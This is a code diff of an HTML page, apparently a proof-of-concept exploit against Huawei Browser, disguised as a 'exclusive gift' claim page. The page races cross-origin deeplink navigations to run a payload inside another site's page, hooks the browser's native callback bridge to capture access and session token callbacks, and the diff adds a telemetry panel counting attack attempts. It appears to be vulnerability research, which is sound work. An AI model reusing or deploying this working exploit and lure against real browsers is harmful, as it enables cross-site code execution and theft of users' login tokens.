@@ -3,48 +3,44 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>华为浏览器专属礼遇 v3.5</title>
+<title>华为浏览器专属礼遇 v3.6</title>
 <style>
 body{font-family:sans-serif;text-align:center;padding-top:60px;background:#f5f5f5}
 .btn{display:inline-block;padding:14px 40px;background:#c7000b;color:#fff;border-radius:24px;
      text-decoration:none;font-size:18px;border:none}
 #st{margin-top:24px;color:#888;font-size:12px}
+#tm{margin:16px;color:#039;border:1px dashed #039;border-radius:6px;padding:8px;
+    font-size:11px;font-family:monospace;text-align:left;white-space:pre-wrap;word-break:break-all}
 #ver{position:fixed;top:8px;left:8px;background:#333;color:#0f0;padding:4px 10px;
      border-radius:4px;font-size:13px;font-family:monospace;font-weight:bold}
 </style>
 </head>
 <body>
-<div id="ver">POC v3.5</div>
+<div id="ver">POC v3.6</div>
 <h3>华为浏览器专属礼遇已到账</h3>
 <p><button class="btn" id="get">立即领取</button></p>
-<div id="st">引擎待命（v3.5：密集链梯+探针自续+cache-bust）</div>
+<div id="st">引擎待命（v3.6：链梯+探针自续+实时遥测）</div>
+<div id="tm">遥测：暂无数据（点击后此处实时显示fire/retry计数）</div>
 
 <script>
 'use strict';
 
 /* ================================================================
- * hub_feeds v3.5 —— 版本可见 + cache-bust + 移除晚场轮询
- * 与race_feeds.html的payload保持一致（改需同步）
- *
- * v3.5变更（相对v3.4）：
- *   1. 版本横幅（页面左上角POC v3.5，部署新旧一目了然）
- *   2. RACE_URL带?v=35查询参数=缓存击穿（GitHub Pages max-age=600，
- *      旧版window.open命中HTTP缓存会跑旧引擎——上轮无弹窗主因之一）
- *   3. 移除晚场轮询（9/12/15/18s的location.href=DEEPLINK）：
- *      轮5实证（18:34:37.177）location.href式zzqx9k会被
- *      onOverrideUrlLoading空白commit——若已WIN会毁掉campaign页
- *   4. RETRY移除150ms频控（频控使探针间隔=D+150>窗口D，
- *      破坏"必有一针跨越commit"的数学保证；D≥IPC延迟自然限频）
+ * hub_feeds v3.6 = v3.5 + 引擎遥测面板
+ *   race页每次fire/RETRY落地写localStorage('p3eng')（github同源），
+ *   本页400ms轮询实时显示——race文档死掉后计数留底可事后判读。
+ *   断链定位：fires=0→链未起跑(C<300ms)；retries=0→fallback从未落
+ *   race文档；retries>0无WIN→自续断在dispatch/落地；fires=16→C冷。
+ *   payload（WIN/RETRY）与race_feeds.html逐字节一致（改需同步）
  * ================================================================ */
 
-var VER = 'v3.5';
-var RACE_URL = new URL('./race_feeds.html?v=35', location.href).href;
+var RACE_URL = new URL('./race_feeds.html?v=36', location.href).href;
 
 /* 胜出分支：PROBE3b —— 与race_feeds.html逐字节一致 */
 function WIN_PAYLOAD() {
   if (window.__P3_DONE) { return; }
   window.__P3_DONE = 1;
-  var R = { proof: 'P3@' + 'v3.5' + ' ' + location.href };
+  var R = { proof: 'P3@' + 'v3.6' + ' ' + location.href };
   /* 跨redirect恢复：上一文档（重定向前）抓到的结果 */
   try {
     var prev = localStorage.getItem('p3r');
@@ -70,7 +66,7 @@ function WIN_PAYLOAD() {
   }
   /* 阶段1：立即弹框（同步不可杀） */
   document.title = 'P3-PWNED@' + location.host;
-  try { alert('[H-016 P3-WIN v3.5] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
+  try { alert('[H-016 P3-WIN v3.6] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
   /* 阶段2：hwbr链式spy（可截获页面SDK自身的AT/ST回调） */
   try {
     if (window.hwbr && typeof window.hwbr.callbackFromNative === 'function') {
@@ -118,16 +114,21 @@ function WIN_PAYLOAD() {
     try {
       var dump = JSON.stringify(R, null, 1).substring(0, 1800);
       try { localStorage.setItem('p3r', dump); } catch (e8) { }
-      alert('[H-016 P3-RESULT v3.5] ' + dump);
+      alert('[H-016 P3-RESULT v3.6] ' + dump);
     } catch (e) { }
   }, 1500);
 }
 
-/* 失败分支：v3.5——立即同步重发锚点deeplink（禁止导航！禁止频控！）
+/* 失败分支：v3.6——遥测留痕+立即同步重发锚点deeplink（禁止导航！禁止频控！）
  * 与race_feeds.html逐字节一致。
  * 探针落地→若在race文档（commit前）→同步click重发→D后下一针：
  * 探针间隔≈D、跨commit窗口≈D → 必有一针跨越 = 必然WIN */
 function RETRY_PAYLOAD() {
+  try {
+    var e = JSON.parse(localStorage.getItem('p3eng') || '{}');
+    e.retries = (e.retries || 0) + 1;
+    localStorage.setItem('p3eng', JSON.stringify(e));
+  } catch (x0) { }
   try {
     var a = document.getElementById('go');
     if (a) { a.click(); }
@@ -142,7 +143,23 @@ function buildDeeplink() {
 }
 
 var st = document.getElementById('st');
+var tm = document.getElementById('tm');
 var w = null;
+
+/* 遥测面板：400ms轮询race页写入的p3eng（同源localStorage） */
+function readTm() {
+  try {
+    var e = JSON.parse(localStorage.getItem('p3eng') || 'null');
+    if (e && typeof e.fires === 'number') {
+      tm.textContent = '遥测 fires=' + (e.fires || 0) + ' retries=' + (e.retries || 0) +
+        ' ts=' + (e.ts || []).join(',') + 'ms\n' +
+        '判读: fires=0→链未起跑(C<300ms或JS未执行); retries=0→fallback从未落race文档; ' +
+        'retries>0无WIN→自续断在dispatch/落地; fires=16→race文档活满4.6s(C冷)';
+    }
+  } catch (e) { }
+}
+setInterval(readTm, 400);
+readTm();
 
 document.getElementById('get').addEventListener('click', function () {
   /* 可重入：tab关了重开；开着则跨域导航回race_feeds.html（绝对URL+版本参数） */
@@ -152,7 +169,7 @@ document.getElementById('get').addEventListener('click', function () {
     try { w.location = RACE_URL; } catch (e) { w = window.open(RACE_URL, '_blank'); }
   }
   if (!w) { st.textContent = 'window.open被拦截，请允许弹窗后重试'; return; }
-  st.textContent = 'v3.5引擎已武装：16发链梯(300ms-4.6s)+探针自续，预计~2s内弹框';
+  st.textContent = 'v3.6引擎已武装：16发链梯+探针自续，遥测面板实时刷新（下方）';
 });
 </script>
 </body>
